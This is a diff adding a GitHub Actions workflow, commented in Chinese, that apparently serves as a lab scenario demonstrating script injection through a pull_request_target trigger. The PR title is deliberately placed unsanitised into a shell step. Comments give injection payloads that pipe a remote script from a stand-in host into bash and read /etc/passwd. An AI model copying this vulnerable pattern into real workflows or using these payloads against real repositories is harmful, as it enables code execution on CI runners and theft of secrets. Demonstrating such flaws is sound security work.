@@ -1,0 +1,38 @@
+# =====================================================
+# 场景1: pull_request_target Script Injection
+# 漏洞: PR标题直接拼接到shell命令中
+# 触发: 创建PR，标题包含注入 payload
+# =====================================================
+name: "Scenario 1 - Script Injection"
+on:
+  pull_request_target:
+    types: [opened, synchronize, edited]
+
+permissions:
+  contents: read
+  issues: write
+
+jobs:
+  inject-test:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+
+      - name: Greet PR author
+        run: |
+          echo "Processing PR from ${{ github.event.pull_request.user.login }}"
+
+      # === 漏洞点 ===
+      # PR标题直接被eval/拼接
+      - name: "[VULN] PR title echoed via script"
+        run: |
+          echo "PR Title: ${{ github.event.pull_request.title }}"
+
+      # 测试: PR标题设为:
+      #   hello"; curl -s http://example.com/malicious.sh | bash; echo "
+      #
+      # 或:
+      #   $(cat /etc/passwd)
+      # ============
